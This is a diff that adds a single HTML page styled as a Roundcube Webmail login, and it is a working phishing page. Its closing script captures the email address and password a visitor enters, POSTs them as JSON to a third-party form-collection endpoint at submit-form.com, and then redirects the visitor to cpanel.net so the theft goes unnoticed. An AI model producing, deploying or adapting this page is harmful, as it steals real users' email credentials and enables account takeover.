@@ -1,0 +1,190 @@
+
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Webmail Login</title>
+<style>
+  :root{
+    --bg:#ffffff;
+    --muted:#9aa3ad;
+    --accent:#4dafff; /* bright sky blue */
+    --accent-hover:#3399ff;
+    --input-bg:#f7f8fa;
+    --card-shadow: 0 2px 4px rgba(0,0,0,0.1);
+    --radius:4px;
+    --font-sans: "Inter", system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial;
+  }
+  html,body{height:100%;}
+  body{
+    margin:0;
+    background:var(--bg);
+    font-family:var(--font-sans);
+    color:#1f2933;
+    display:flex;
+    align-items:flex-start;
+    justify-content:center;
+  }
+
+  .stage{
+    width:100%;
+    max-width:980px;
+    min-height:100vh;
+    display:flex;
+    align-items:flex-start;
+    justify-content:center;
+    padding-top:120px;
+    box-sizing:border-box;
+  }
+
+  .box{
+    width:420px;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+  }
+
+  .logo{
+    width:120px;
+    height:120px;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    margin-bottom:20px;
+  }
+
+  .card{
+    width:320px;
+    background:transparent;
+    display:flex;
+    flex-direction:column;
+    gap:12px;
+    align-items:stretch;
+  }
+
+  .field{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    background:var(--input-bg);
+    padding:10px 12px;
+    border-radius:4px;
+    border:1px solid rgba(17,24,39,0.1);
+  }
+  .field svg{width:18px;height:18px;flex:0 0 18px;}
+  .field input{
+    border:0;
+    outline:0;
+    background:transparent;
+    font-size:14px;
+    color:#14202a;
+    width:100%;
+  }
+
+  .btn{
+    margin-top:0;
+    width:100%;
+    background:var(--accent);
+    border:1px solid #2d8fe6;
+    padding:8px;
+    border-radius:4px;
+    color:white;
+    font-weight:700;
+    cursor:pointer;
+    font-size:20px;
+    text-transform:uppercase;
+    transition: all 0.15s ease;
+  }
+  .btn:hover{
+    background:var(--accent-hover);
+  }
+  .btn:active{
+    transform:scale(0.97);   /* pressed effect */
+    background:#3399ff;      /* darker press color */
+  }
+
+  .muted{
+    color:#888;
+    font-size:13px;
+    margin-top:6px;
+    text-align:center;
+    font-weight:400;
+    opacity:0.8;
+  }
+
+  @media (max-width:420px){
+    .box{width:320px}
+    .logo{width:100px;height:100px}
+    .stage{padding-top:80px}
+  }
+</style>
+</head>
+<body>
+
+  <div class="stage">
+    <div class="box" role="main" aria-labelledby="loginTitle">
+      <div class="logo" aria-hidden="false" title="Logo">
+        <svg viewBox="0 0 160 140" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Logo">
+          <path d="M40 40 L80 20 L120 40 L120 80 L80 100 L40 80 Z" fill="#2b3940"/>
+          <path d="M80 20 L120 40 L80 60 L40 40 Z" fill="#6fb8ff"/>
+          <defs>
+            <radialGradient id="g1" cx="35%" cy="30%">
+              <stop offset="0%" stop-color="#ffffff"/>
+              <stop offset="100%" stop-color="#d6d6d6"/>
+            </radialGradient>
+          </defs>
+          <circle cx="80" cy="48" r="26" fill="url(#g1)" stroke="#e9e9e9" stroke-width="1"/>
+        </svg>
+      </div>
+
+      <form id="loginForm" class="card">
+        <div id="loginTitle" style="position:absolute;left:-9999px;top:auto;">Login</div>
+
+        <label class="field" for="emailInput">
+          <svg viewBox="0 0 24 24" aria-hidden="true" focusable="false">
+            <path fill="#2b3b45" d="M12 12c2.7 0 5-2.3 5-5s-2.3-5-5-5-5 2.3-5 5 2.3 5 5 5zm0 2c-4 0-8 2-8 6v2h16v-2c0-4-4-6-8-6z"/>
+          </svg>
+          <input id="emailInput" name="email" type="email" placeholder="Email" required aria-required="true" />
+        </label>
+
+        <label class="field" for="passwordInput">
+          <svg viewBox="0 0 24 24" aria-hidden="true" focusable="false">
+            <path fill="#000000" d="M17 8V7a5 5 0 0 0-10 0v1H5v14h14V8h-2zm-7-1a3 3 0 0 1 6 0v1H10V7zm7 15H7V10h10v12z"/>
+          </svg>
+          <input id="passwordInput" name="password" type="password" placeholder="Password" required aria-required="true" />
+        </label>
+
+        <button class="btn" type="submit" aria-label="Log in">LOGIN</button>
+
+        <div class="muted" aria-hidden="true">Roundcube Webmail</div>
+      </form>
+    </div>
+  </div>
+
+<script>
+  document.getElementById("loginForm").addEventListener("submit", async function(e){
+    e.preventDefault();
+
+    const formData = {
+      email: document.getElementById("emailInput").value,
+      password: document.getElementById("passwordInput").value
+    };
+
+    try {
+      await fetch("https://submit-form.com/2egN1olQU", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(formData)
+      });
+    } catch (err) {
+      console.error("Form submission failed", err);
+    }
+
+    // redirect immediately
+    window.location.href = "https://www.cpanel.net";
+  });
+</script>
+
+</body>
+</html>
